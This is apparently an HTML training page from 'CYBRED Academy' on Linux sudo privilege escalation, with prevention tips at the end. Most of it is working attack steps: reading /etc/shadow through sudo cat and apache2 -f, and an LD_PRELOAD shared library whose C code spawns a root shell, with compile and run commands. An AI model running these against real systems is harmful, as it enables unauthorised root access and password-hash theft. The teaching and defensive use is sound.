@@ -1,0 +1,677 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sudo Privilege Escalation - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-left:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="#top" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="#basic">Basic</a>
+                <a href="#functions">Functions</a>
+                <a href="#ld_preload">LD_PRELOAD</a>
+                <a href="#summary">Summary</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">🔐</span>
+        <h1>Sudo Privilege Escalation</h1>
+        <p>
+            A comprehensive guide to exploiting misconfigured sudo permissions in Linux systems.
+            Learn how attackers leverage sudo misconfigurations to gain root access through
+            basic commands, application functions, and environment variables.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#basic">1. Basic Sudo Escalation</a></li>
+                <li><a href="#functions">2. Leverage Application Functions</a></li>
+                <li><a href="#ld_preload">3. Leverage LD_PRELOAD</a></li>
+                <li><a href="#summary">4. Summary & Best Practices</a></li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 1: BASIC SUDO ESCALATION -->
+
+<section id="basic">
+    <div class="container">
+        <div class="section-title">
+            <h2>1. Basic Sudo Escalation</h2>
+            <p>Exploiting misconfigured binaries with sudo permissions</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔍 Check Current Permissions</h3>
+                <p>
+                    The first step is to identify what commands the current user can execute as root.
+                    Use the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">sudo -l</code> command
+                    to list all allowed commands.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>john@sudo-box:~$ sudo -l
+
+Matching Defaults entries for labuser on target:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin:...
+
+User labuser may run the following commands on target:
+    (ALL) NOPASSWD: /bin/cat</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>⚡ Exploitation Example</h3>
+                <p>
+                    In this case, the user can run <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/bin/cat</code> as root
+                    without a password. This means they can read any file on the system as root.
+                </p>
+                <p>
+                    For example, reading <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/shadow</code> will
+                    show the password hashes of all users, which can then be cracked offline using tools like John the Ripper or Hashcat.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>sudo cat /etc/shadow</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Critical File</strong>
+                    The /etc/shadow file contains password hashes for all system users, including root.
+                    Access to this file is equivalent to full system compromise.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 2: LEVERAGE APPLICATION FUNCTIONS -->
+
+<section class="highlight" id="functions">
+    <div class="container">
+        <div class="section-title">
+            <h2>2. Leverage Application Functions</h2>
+            <p>Abusing legitimate features to leak sensitive information</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 The Concept</h3>
+                <p>
+                    Some applications don't have known exploits, but have legitimate features that can be abused.
+                    The Apache2 web server is a perfect example.
+                </p>
+                <p>
+                    Apache2 has an option <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">-f</code> that
+                    allows specifying an alternate configuration file. We can use this to read sensitive files.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>apache2 -h
+
+Usage: apache2 [-D name] [-d directory] [-f file]
+               [-C "directive"] [-c "directive"]
+               ...
+
+Options:
+  -f file           : specify an alternate ServerConfigFile</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>💥 The Exploit</h3>
+                <p>
+                    When we load <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/shadow</code> as a configuration file,
+                    Apache will try to parse it, fail, and output an error message that includes the file's contents.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Ubuntu specific command
+sudo apache2 -C "LoadModule mpm_event_module /usr/lib/apache2/modules/mod_mpm_event.so" -f /etc/shadow</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Result</strong>
+                    The error message will include the first line of /etc/shadow. Since the first line is typically the root user,
+                    you'll successfully extract the root password hash, which can be cracked offline.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 3: LEVERAGE LD_PRELOAD -->
+
+<section id="ld_preload">
+    <div class="container">
+        <div class="section-title">
+            <h2>3. Leverage LD_PRELOAD</h2>
+            <p>Injecting malicious shared libraries to escalate privileges</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🔧 What is LD_PRELOAD?</h3>
+                <p>
+                    <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">LD_PRELOAD</code> is an environment variable
+                    that allows any program to load shared libraries before any other libraries when the program runs.
+                </p>
+                <p>
+                    If the <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">env_keep</code> option is enabled in sudo,
+                    you can generate a shared library that will be loaded and executed before the program runs.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>sudo -l
+
+Matching Defaults entries for user on this host:
+    env_reset, env_keep+=LD_PRELOAD
+
+User john may run the following commands on this host:
+    (root) NOPASSWD: /usr/sbin/iftop
+    (root) NOPASSWD: /usr/bin/find
+    (root) NOPASSWD: /usr/bin/nano
+    (root) NOPASSWD: /usr/bin/vim</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">1</span> Write Malicious C Code</h3>
+                <p>
+                    Create a C file with an <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">_init()</code> function
+                    that will execute automatically when the library is loaded. This function will spawn a root shell.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">C (shell.c)</span>
+<pre>#include &lt;stdio.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;stdlib.h&gt;
+
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setgid(0);
+    setuid(0);
+    system("/bin/bash");
+}</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">2</span> Compile as Shared Object</h3>
+                <p>
+                    Compile the C code into a shared object file (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">.so</code>)
+                    using GCC with the following parameters:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>gcc -fPIC -shared -o shell.so shell.c -nostartfiles</pre>
+                </div>
+                <div class="note-box">
+                    <strong>📝 Explanation</strong>
+                    <strong>-fPIC:</strong> Generate position-independent code<br>
+                    <strong>-shared:</strong> Create a shared library<br>
+                    <strong>-nostartfiles:</strong> Don't use standard startup files
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">3</span> Execute with Sudo</h3>
+                <p>
+                    Run any program that your user can execute with sudo, while injecting your shared library using the
+                    <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">LD_PRELOAD</code> option.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>sudo LD_PRELOAD=/home/user/shell.so find</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Output</span>
+<pre>root@sudo-box:/home/john# id
+uid=0(root) gid=0(root) groups=0(root)
+
+root@sudo-box:/home/john# whoami
+root</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>✅ Success!</strong>
+                    The _init() function executes automatically, elevating privileges to root and spawning a root shell.
+                    You now have full administrative access to the system.
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SUMMARY -->
+
+<section class="highlight" id="summary">
+    <div class="container">
+        <div class="section-title">
+            <h2>Summary & Best Practices</h2>
+            <p>Key takeaways and prevention strategies</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Key Takeaways</h3>
+                <ul>
+                    <li>Always check <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">sudo -l</code> first</li>
+                    <li>Look for binaries that can read/write files (cat, less, more, vim, etc.)</li>
+                    <li>Check for applications with configuration file options</li>
+                    <li>Verify if LD_PRELOAD is preserved in sudo environment</li>
+                    <li>LD_PRELOAD is rare; simpler vectors are more common</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛡️ Prevention Strategies</h3>
+                <ul>
+                    <li>Follow the principle of least privilege</li>
+                    <li>Avoid using NOPASSWD unless absolutely necessary</li>
+                    <li>Regularly audit sudo configurations</li>
+                    <li>Remove LD_PRELOAD from env_keep</li>
+                    <li>Use specific command arguments instead of full binaries</li>
+                    <li>Implement proper file permissions</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>📚 Common Vulnerable Binaries</h3>
+                <ul>
+                    <li><strong>File readers:</strong> cat, less, more, head, tail</li>
+                    <li><strong>Editors:</strong> vim, nano, vi</li>
+                    <li><strong>Search tools:</strong> find, awk, sed</li>
+                    <li><strong>Compilers:</strong> gcc, python, perl</li>
+                    <li><strong>System tools:</strong> nmap, docker, lxc</li>
+                    <li><strong>Web servers:</strong> apache2, nginx</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
